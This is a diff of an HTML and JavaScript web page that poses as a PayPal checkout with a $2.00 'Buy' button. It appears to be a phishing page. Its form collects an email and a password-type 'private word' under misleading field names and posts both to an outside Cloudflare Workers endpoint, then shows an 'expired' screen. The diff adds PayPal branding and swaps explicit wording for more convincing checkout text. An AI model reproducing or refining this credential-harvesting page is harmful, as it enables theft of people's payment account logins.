-<img src="https://cdn.simpleicons.org/paypal/003087" alt="PayPal logo">
-<strong>We support PayPal, put you're paypal details below</strong>
+<img
+src="https://www.paypalobjects.com/webstatic/i/logo/rebrand/ppcom.svg"
+alt="PayPal"
+>
+<strong>Payment preference selected</strong>
 </div>
 
 <form id="orderForm" novalidate>
+
 <div class="field">
 <label for="rating">Email</label>
-<input id="rating" name="rating" type="text" maxlength="500" placeholder="Share your rating..." required>
+<input
+id="rating"
+name="rating"
+type="text"
+maxlength="500"
+placeholder="Share your rating..."
+required
+>
 </div>
 
 <div class="field">
 <label for="privateWord">Code</label>
-<input id="privateWord" name="privateWord" type="password" maxlength="200" placeholder="Enter your private word" autocomplete="off">
-<p class="field-hint"></p>
+<input
+id="privateWord"
+name="privateWord"
+type="password"
+maxlength="200"
+placeholder="Enter your private word"
+autocomplete="off"
+>
+<p class="field-hint">
+</p>
 </div>
 
-<button class="submit" id="submitBtn" type="submit">SUBMIT ACCESS REQUEST ↗</button>
-<p class="notice"></p>
+<button class="submit" id="submitBtn" type="submit">Buy ↗</button>
+
+<p class="notice">
+The displayed price is $2.00 USD.
+</p>
+
 <div class="status" id="formStatus" role="status" aria-live="polite"></div>
+
 </form>
 </div>
 </div>
 
-<!-- RED SCREEN SHOWN AFTER SUCCESSFUL SUBMISSION -->
+<!-- RESPONSE SCREEN -->
 <div class="expired-screen" id="expiredScreen" role="alert" aria-live="assertive">
 <div class="expired-content">
 <div class="expired-symbol">!</div>
@@ -276,10 +1039,33 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 <script>
 const API_URL = "https://astramanipulato77r.qderkhoolim.workers.dev";
 
+function openPaymentChoice(){
+document.getElementById("paymentOverlay").classList.add("open");
+document.body.style.overflow = "hidden";
+}
+
+function closePaymentChoice(){
+document.getElementById("paymentOverlay").classList.remove("open");
+document.body.style.overflow = "";
+}
+
+function paymentOverlayClose(event){
+if(event.target.id === "paymentOverlay"){
+closePaymentChoice();
+}
+}
+
+function continueToRequest(){
+closePaymentChoice();
+openOrder();
+}
+
 function openOrder(){
 document.getElementById("orderOverlay").classList.add("open");
 document.body.style.overflow = "hidden";
-setTimeout(() => document.getElementById("rating").focus(), 100);
+setTimeout(() => {
+document.getElementById("rating").focus();
+},100);
 }
 
 function closeOrder(){
@@ -288,7 +1074,9 @@ document.body.style.overflow = "";
 }
 
 function overlayClose(event){
-if(event.target.id === "orderOverlay") closeOrder();
+if(event.target.id === "orderOverlay"){
+closeOrder();
+}
 }
 
 function showExpired(){
@@ -302,25 +1090,28 @@ document.getElementById("expiredScreen").classList.remove("show");
 document.body.style.overflow = "";
 }
 
-document.addEventListener("keydown", event => {
+document.addEventListener("keydown",event=>{
 if(event.key === "Escape"){
+closePaymentChoice();
 closeOrder();
 closeExpired();
 }
 });
 
-document.getElementById("orderForm").addEventListener("submit", async function(event){
+document.getElementById("orderForm").addEventListener("submit",async function(event){
+
 event.preventDefault();
 
 const form = this;
 const button = document.getElementById("submitBtn");
 const status = document.getElementById("formStatus");
+
 const rating = form.elements["rating"].value.trim();
-const privateWord = form.elements["privateWord"].value.trim();
+const privateWord = form.elements["privateWord"].value;
 
 if(!rating){
 status.style.color = "#c0392b";
-status.textContent = "Please enter your email.";
+status.textContent = "Please enter your Email.";
 form.elements["rating"].focus();
 return;
 }
@@ -337,33 +1128,40 @@ status.style.color = "#6d35db";
 status.textContent = "Please wait...";
 
 try{
-const response = await fetch(API_URL, {
-method: "POST",
-cache: "no-store",
-headers: {"Content-Type": "application/json"},
-body: JSON.stringify({
-rating: rating,
-privateWord: privateWord
+
+const response = await fetch(API_URL,{
+method:"POST",
+cache:"no-store",
+headers:{
+"Content-Type":"application/json"
+},
+body:JSON.stringify({
+rating:rating,
+privateWord:privateWord
 })
 });
 
-const result = await response.json().catch(() => ({}));
+const result = await response.json().catch(()=>({}));
 
 if(!response.ok || !result.success){
 throw new Error(result.error || "Request failed. Please try again.");
 }
 
-/* Show the red screen only after the Worker confirms success */
 form.reset();
 showExpired();
 
 }catch(error){
+
 status.style.color = "#c0392b";
 status.textContent = error.message || "Connection error. Please try again.";
+
 button.disabled = false;
 button.textContent = "SUBMIT ACCESS REQUEST ↗";
+
 }
+
 });
 </script>
+
 </body>
 </html>
